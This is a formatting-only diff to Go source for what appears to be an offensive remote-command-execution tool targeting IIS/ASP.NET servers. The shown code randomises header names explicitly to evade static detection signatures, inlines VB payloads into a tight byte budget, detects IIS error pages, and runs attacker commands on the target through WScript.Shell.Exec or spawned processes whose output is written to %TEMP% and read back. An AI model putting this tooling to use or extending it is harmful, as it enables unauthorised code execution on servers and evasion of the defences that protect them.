@@ -12,6 +12,7 @@ import (
 	"strings"
 	"sync"
 	"time"
+
 	"github.com/fatih/color"
 )
 
@@ -108,8 +109,8 @@ func nemesNewMarks() *nemesMarks {
 		// Tight budget for the check payload — "X-" + 3 random = 5 chars matches
 		// the legacy "X-Cmd" shape; 6-char random value still gives ~2 billion
 		// combinations, enough to miss static signatures on the v1.91 shape.
-		hdrName:  "X-" + randAlnum(3),
-		hdrVal:   randAlnum(6),
+		hdrName: "X-" + randAlnum(3),
+		hdrVal:  randAlnum(6),
 		// 3 random alnum suffix = 5 chars total (same length as legacy "X-Cmd" / "X-C").
 		// Short on purpose: the payload inlines these header names into the VB
 		// source, which is already tight against the 260-byte budget.
@@ -117,11 +118,11 @@ func nemesNewMarks() *nemesMarks {
 		shellHdr: "X-" + randAlnum(3),
 		// Short %TEMP% file names keep the read payload inside the 260-byte budget.
 		// They're still randomised per run so two runs don't collide on disk.
-		outFile:  randAlnum(3),
-		errFile:  randAlnum(3),
-		endMark:  randAlnum(12),
-		pad:      randAlnum(42),
-		query:    "?" + randAlnum(3),
+		outFile: randAlnum(3),
+		errFile: randAlnum(3),
+		endMark: randAlnum(12),
+		pad:     randAlnum(42),
+		query:   "?" + randAlnum(3),
 	}
 	m.markRe = regexp.MustCompile(regexp.QuoteMeta(m.markFull) + `([^\s<>&"']{1,63})`)
 	return m
@@ -873,14 +874,14 @@ func nemesIsErrorPage(status string, body []byte) bool {
 	}
 	lo := bytes.ToLower(body)
 	for _, needle := range [][]byte{
-		[]byte("<title>iis "),              // "<title>IIS 10.0 Detailed Error - 400 Bad Request</title>"
-		[]byte("iis detailed error"),       // body header text on detailed-error pages
+		[]byte("<title>iis "),        // "<title>IIS 10.0 Detailed Error - 400 Bad Request</title>"
+		[]byte("iis detailed error"), // body header text on detailed-error pages
 		[]byte("detailed error information"),
-		[]byte("http error "),              // "HTTP Error 400.0"
-		[]byte("server error in '"),        // ASP.NET yellow screen
-		[]byte("requested url</div>"),      // specific label on the IIS error page
-		[]byte("physical path</div>"),      // same
-		[]byte("<h3>module</h3>"),           // IIS detailed error "Module" column
+		[]byte("http error "),         // "HTTP Error 400.0"
+		[]byte("server error in '"),   // ASP.NET yellow screen
+		[]byte("requested url</div>"), // specific label on the IIS error page
+		[]byte("physical path</div>"), // same
+		[]byte("<h3>module</h3>"),     // IIS detailed error "Module" column
 	} {
 		if bytes.Contains(lo, needle) {
 			return true
@@ -1200,12 +1201,13 @@ func nemesBuildCmdline(command string, m *nemesMarks) string {
 }
 
 // nemesExec runs one command and returns its output. Two modes (o.execMode):
-//   temp  (default): a spawn request starts the process and writes stdout/stderr to
-//                    %TEMP%\o/%TEMP%\e, then a read request pulls them back. Captures
-//                    both streams; two requests; leaves two temp files on disk.
-//   shell          : a single request runs WScript.Shell.Exec (command in the X-Cmd
-//                    header) and reflects stdout in the response body. One request,
-//                    no disk artifacts; stdout only.
+//
+//	temp  (default): a spawn request starts the process and writes stdout/stderr to
+//	                 %TEMP%\o/%TEMP%\e, then a read request pulls them back. Captures
+//	                 both streams; two requests; leaves two temp files on disk.
+//	shell          : a single request runs WScript.Shell.Exec (command in the X-Cmd
+//	                 header) and reflects stdout in the response body. One request,
+//	                 no disk artifacts; stdout only.
 func nemesExec(st *httpStats, target string, o nemesOptions, command string, readRetries int, readDelay time.Duration) nemesExecResult {
 	// Technique=auto: sweep universal (user's execMode) then csharp (coerced to
 	// shell, the only exec payload csharp has). Fallback is the same ordering as
